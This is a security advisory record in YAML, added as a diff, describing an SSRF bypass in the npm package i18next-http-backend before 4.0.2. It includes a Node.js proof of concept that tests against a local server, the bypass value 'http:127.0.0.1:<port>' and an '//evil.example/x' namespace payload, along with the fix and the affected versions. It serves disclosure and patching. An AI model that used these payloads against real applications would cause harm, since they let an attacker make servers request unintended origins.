@@ -1,0 +1,221 @@
+advisory_id: GHSA-xvq9-wjp8-hwqf
+datasource_id: github_osv/GHSA-xvq9-wjp8-hwqf
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-xvq9-wjp8-hwqf/GHSA-xvq9-wjp8-hwqf.json
+aliases:
+  - CVE-2026-105800
+summary: |
+  i18next-http-backend incomplete URL validation permits SSRF
+  There is an SSRF vulnerability when using `i18next-http-backend`. A colon in an attacker-controlled language value can make a custom path template request an unintended origin.
+
+  This is reachable under the following conditions: Attacker controls i18next language or namespace input that is interpolated into loadPath.
+
+  ## Proof of Concept
+
+  ```js
+  // SSRF through a colon-only URL scheme in i18next-http-backend interpolation.
+  const http = require("node:http");
+  const Backend = require("i18next-http-backend");
+
+  function read(backend, lng, ns) {
+    return new Promise((resolve) => {
+      backend.read(lng, ns, (err) => resolve(err));
+    });
+  }
+
+  async function main() {
+    let gotRequest = false;
+    const server = http.createServer((req, res) => {
+      gotRequest = req.url === "/common.json";
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end("{}");
+    });
+
+    await new Promise((resolve) => server.listen(0, "127.0.0.1", resolve));
+    const backend = new Backend(null, { loadPath: "{{lng}}/{{ns}}.json" });
+    const lng = `http:127.0.0.1:${server.address().port}`;
+
+    const err = await read(backend, lng, "common");
+    server.close();
+
+    const vulnerable = gotRequest && !err;
+    console.log(vulnerable ? "VULNERABLE" : "SAFE");
+    if (!vulnerable) process.exitCode = 1;
+  }
+
+  main();
+  ```
+
+  Run:
+
+  ```bash
+  npm install --ignore-scripts
+  node poc.js
+  ```
+
+  The expected result is:
+
+  ```text
+  VULNERABLE
+  ```
+
+  ## Why the Previous Patch Was Incomplete
+
+  This vulnerability is caused by an incomplete patch for [CVE-2026-41691](https://github.com/advisories/GHSA-q89c-q3h5-w34g). The previous patch addressed the following behavior: Original hardening blocks path traversal and selected URL-control characters in lng/ns.
+
+  The following bypass remains in the current release: lng=http:127.0.0.1:<port> with loadPath={{lng}}/{{ns}}.json; colon is not blocked and produces an outbound request.
+
+  ## Impact
+
+  The attacker-controlled language or namespace value can redirect the backend request to an unintended origin, resulting in URL injection and possible SSRF.
+
+  ## Recommended Fix
+
+  Parse the final URL and require it to remain within the intended origin and path. If absolute URLs are supported, validate them against an explicit allowlist.
+
+  Please let us know if you need any additional information or clarification. We are happy to prepare a pull request if that would be helpful. Thank you for reviewing this report.
+
+  ## Maintainer note
+
+  Confirmed and fixed in 4.0.2 (commit i18next/i18next-http-backend@07e0288).
+
+  **Preconditions.** The bypass only works when the `loadPath` / `addPath` template *begins* directly with `{{lng}}` or `{{ns}}` — no origin and no leading `/`, e.g. `{{lng}}/{{ns}}.json`. Only in that position is `http:` parsed as a URL scheme. The default `/locales/{{lng}}/{{ns}}.json` and every template with a leading path or origin are **not** affected: a colon inside a path segment has no structural meaning there, and the resulting string is rejected as an invalid URL. The same template shape also allowed an `ns` value such as `//evil.example/x` to become a protocol-relative URL in browsers.
+
+  **Fix.** `:` is now rejected in both `lng` and `ns` values, and `//` in `ns` values. No BCP-47 language code contains a colon, and `:` is i18next's default namespace separator, so no usable namespace name does either.
+
+  **Affected range.** Versions before 3.0.5 had no validation at all and are reachable through this vector too, so the affected range is `< 4.0.2` rather than `>= 3.0.5, <= 4.0.1`.
+impacted_packages:
+  - purl: pkg:npm/i18next-http-backend
+    affected_versions: vers:npm/<4.0.2
+    fixed_versions: vers:npm/4.0.2
+    affected_packages:
+      - pkg:npm/i18next-http-backend@0.0.1-security
+      - pkg:npm/i18next-http-backend@1.0.0
+      - pkg:npm/i18next-http-backend@1.0.1
+      - pkg:npm/i18next-http-backend@1.0.2
+      - pkg:npm/i18next-http-backend@1.0.3
+      - pkg:npm/i18next-http-backend@1.0.4
+      - pkg:npm/i18next-http-backend@1.0.5
+      - pkg:npm/i18next-http-backend@1.0.6
+      - pkg:npm/i18next-http-backend@1.0.7
+      - pkg:npm/i18next-http-backend@1.0.8
+      - pkg:npm/i18next-http-backend@1.0.9
+      - pkg:npm/i18next-http-backend@1.0.10
+      - pkg:npm/i18next-http-backend@1.0.11
+      - pkg:npm/i18next-http-backend@1.0.12
+      - pkg:npm/i18next-http-backend@1.0.13
+      - pkg:npm/i18next-http-backend@1.0.14
+      - pkg:npm/i18next-http-backend@1.0.15
+      - pkg:npm/i18next-http-backend@1.0.16
+      - pkg:npm/i18next-http-backend@1.0.17
+      - pkg:npm/i18next-http-backend@1.0.18
+      - pkg:npm/i18next-http-backend@1.0.19
+      - pkg:npm/i18next-http-backend@1.0.20
+      - pkg:npm/i18next-http-backend@1.0.21
+      - pkg:npm/i18next-http-backend@1.0.22
+      - pkg:npm/i18next-http-backend@1.0.23
+      - pkg:npm/i18next-http-backend@1.0.24
+      - pkg:npm/i18next-http-backend@1.1.0
+      - pkg:npm/i18next-http-backend@1.1.1
+      - pkg:npm/i18next-http-backend@1.2.0
+      - pkg:npm/i18next-http-backend@1.2.1
+      - pkg:npm/i18next-http-backend@1.2.2
+      - pkg:npm/i18next-http-backend@1.2.3
+      - pkg:npm/i18next-http-backend@1.2.4
+      - pkg:npm/i18next-http-backend@1.2.5
+      - pkg:npm/i18next-http-backend@1.2.6
+      - pkg:npm/i18next-http-backend@1.2.7
+      - pkg:npm/i18next-http-backend@1.2.8
+      - pkg:npm/i18next-http-backend@1.3.0
+      - pkg:npm/i18next-http-backend@1.3.1
+      - pkg:npm/i18next-http-backend@1.3.2
+      - pkg:npm/i18next-http-backend@1.4.0
+      - pkg:npm/i18next-http-backend@1.4.1
+      - pkg:npm/i18next-http-backend@1.4.2
+      - pkg:npm/i18next-http-backend@1.4.3
+      - pkg:npm/i18next-http-backend@1.4.4
+      - pkg:npm/i18next-http-backend@1.4.5
+      - pkg:npm/i18next-http-backend@2.0.0
+      - pkg:npm/i18next-http-backend@2.0.1
+      - pkg:npm/i18next-http-backend@2.0.2
+      - pkg:npm/i18next-http-backend@2.1.0
+      - pkg:npm/i18next-http-backend@2.1.1
+      - pkg:npm/i18next-http-backend@2.2.0
+      - pkg:npm/i18next-http-backend@2.2.1
+      - pkg:npm/i18next-http-backend@2.2.2
+      - pkg:npm/i18next-http-backend@2.3.0
+      - pkg:npm/i18next-http-backend@2.3.1
+      - pkg:npm/i18next-http-backend@2.4.0
+      - pkg:npm/i18next-http-backend@2.4.1
+      - pkg:npm/i18next-http-backend@2.4.2
+      - pkg:npm/i18next-http-backend@2.4.3
+      - pkg:npm/i18next-http-backend@2.5.0
+      - pkg:npm/i18next-http-backend@2.5.1
+      - pkg:npm/i18next-http-backend@2.5.2
+      - pkg:npm/i18next-http-backend@2.6.0
+      - pkg:npm/i18next-http-backend@2.6.1
+      - pkg:npm/i18next-http-backend@2.6.2
+      - pkg:npm/i18next-http-backend@2.7.0
+      - pkg:npm/i18next-http-backend@2.7.1
+      - pkg:npm/i18next-http-backend@2.7.2
+      - pkg:npm/i18next-http-backend@2.7.3
+      - pkg:npm/i18next-http-backend@3.0.0
+      - pkg:npm/i18next-http-backend@3.0.1
+      - pkg:npm/i18next-http-backend@3.0.2
+      - pkg:npm/i18next-http-backend@3.0.4
+      - pkg:npm/i18next-http-backend@3.0.5
+      - pkg:npm/i18next-http-backend@3.0.6
+      - pkg:npm/i18next-http-backend@4.0.0
+      - pkg:npm/i18next-http-backend@4.0.1
+    fixed_packages:
+      - pkg:npm/i18next-http-backend@4.0.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/i18next/i18next-http-backend
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/i18next/i18next-http-backend
+        commit: 07e028862b25d0b9251bf3cafb92be2d35285f85
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '3.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:N/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-xvq9-wjp8-hwqf/GHSA-xvq9-wjp8-hwqf.json
+  - score: LOW
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-74
+  - CWE-918
+references:
+  - url: https://github.com/i18next/i18next-http-backend
+    reference_type:
+    reference_id:
+  - url: https://github.com/i18next/i18next-http-backend/commit/07e028862b25d0b9251bf3cafb92be2d35285f85
+    reference_type:
+    reference_id:
+  - url: https://github.com/i18next/i18next-http-backend/releases/tag/v4.0.2
+    reference_type:
+    reference_id:
+  - url: https://github.com/i18next/i18next-http-backend/security/advisories/GHSA-xvq9-wjp8-hwqf
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-105800
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-06 15:33:33+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.3'
+  risk_score: '1.6'
